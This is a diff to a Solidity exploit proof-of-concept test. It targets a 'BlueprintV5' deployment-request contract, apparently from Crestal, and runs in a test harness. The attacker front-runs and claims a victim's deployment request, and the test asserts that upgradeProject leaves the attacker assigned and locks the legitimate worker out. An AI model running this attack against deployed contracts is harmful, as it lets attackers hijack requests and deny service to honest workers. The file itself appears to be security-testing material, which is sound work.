@@ -3,74 +3,51 @@ pragma solidity ^0.8.26;
 
 import "./ExhibitHarness.sol";
 
-contract BatchClaimer_108_L15_r1 {
-    BlueprintV5 public immutable blueprint;
-
-    constructor(BlueprintV5 _blueprint) {
-        blueprint = _blueprint;
-    }
-
-    function claimAll(bytes32[] calldata projectIds, bytes32[] calldata requestIds) external {
-        for (uint256 i = 0; i < projectIds.length; i++) {
-            blueprint.submitDeploymentRequest(projectIds[i], requestIds[i]);
-        }
-    }
-}
-
 contract Exploit_108_L15_r1 is ExhibitHarness {
-    function _createRequest(address user, bytes32 pid, string memory proposal)
-        private
-        returns (bytes32 reqId)
-    {
+    address internal constant VICTIM = address(0xB0B);
+    address internal constant LEGIT_WORKER = address(0xC0FFEE);
+    address internal constant ATTACKER = address(0xBAD);
+
+    function _createRequest(bytes32 pid, address user) internal returns (bytes32 req) {
         vm.prank(user);
-        reqId = blueprint.createProjectIDAndDeploymentRequest(pid, proposal, "https://app.crestal.network");
+        req = blueprint.createProjectIDAndDeploymentRequest(
+            pid,
+            "eyJ0eXBlIjoiREEifQ==",
+            "https://app.crestal.network"
+        );
     }
 
     function exploit() internal override {
         _impact("token_decimals", 18);
         _impact("cond_front_run", 1);
 
-        bytes32 pid1 = bytes32(uint256(0x1001));
-        bytes32 pid2 = bytes32(uint256(0x1002));
-        bytes32 pid3 = bytes32(uint256(0x1003));
+        bytes32 pid1 = keccak256("project-1");
+        bytes32 pid2 = keccak256("project-2");
 
-        bytes32 req1 = _createRequest(address(0xB0B1), pid1, "proposal-1");
-        bytes32 req2 = _createRequest(address(0xB0B2), pid2, "proposal-2");
-        bytes32 req3 = _createRequest(address(0xB0B3), pid3, "proposal-3");
+        bytes32 req1 = _createRequest(pid1, VICTIM);
+        bytes32 req2 = _createRequest(pid2, VICTIM);
 
-        address honestWorker = address(0xBEEF);
-
-        vm.prank(honestWorker);
-        bool okBefore = _probe(
-            "honestWorkerClaim",
-            address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid1, req1)
+        bytes memory claim1 = abi.encodeWithSignature(
+            "submitDeploymentRequest(bytes32,bytes32)", pid1, req1
         );
-        assertTrue(okBefore, "honest claim before attack failed");
+        vm.prank(LEGIT_WORKER);
+        bool okBefore = _probe("workerClaim", address(blueprint), claim1);
+        assertTrue(okBefore, "legit worker should claim fresh request before attack");
 
-        address attacker = address(0xA77AC);
-        vm.prank(attacker);
-        BatchClaimer_108_L15_r1 claimer = new BatchClaimer_108_L15_r1(blueprint);
+        vm.prank(ATTACKER);
+        blueprint.submitDeploymentRequest(pid2, req2);
 
-        bytes32[] memory pids = new bytes32[](2);
-        bytes32[] memory reqs = new bytes32[](2);
-        pids[0] = pid2;
-        pids[1] = pid3;
-        reqs[0] = req2;
-        reqs[1] = req3;
+        vm.prank(VICTIM);
+        blueprint.upgradeProject(pid2);
 
-        vm.prank(attacker);
-        claimer.claimAll(pids, reqs);
+        (, address deployWorker) = blueprint.requestDeploymentStatus(req2);
+        assertEq(deployWorker, ATTACKER, "upgradeProject must not clear deployWorkerAddr");
 
-        (, address assignedWorker) = blueprint.requestDeploymentStatus(req2);
-        assertEq(assignedWorker, address(claimer), "attacker contract did not claim request");
-
-        vm.prank(honestWorker);
-        bool okAfter = _probe(
-            "honestWorkerClaim",
-            address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid2, req2)
+        bytes memory claim2 = abi.encodeWithSignature(
+            "submitDeploymentRequest(bytes32,bytes32)", pid2, req2
         );
-        assertFalse(okAfter, "honest claim after attack should revert");
+        vm.prank(LEGIT_WORKER);
+        bool okAfter = _probe("workerClaim", address(blueprint), claim2);
+        assertFalse(okAfter, "legit worker blocked after attacker claim");
     }
 }
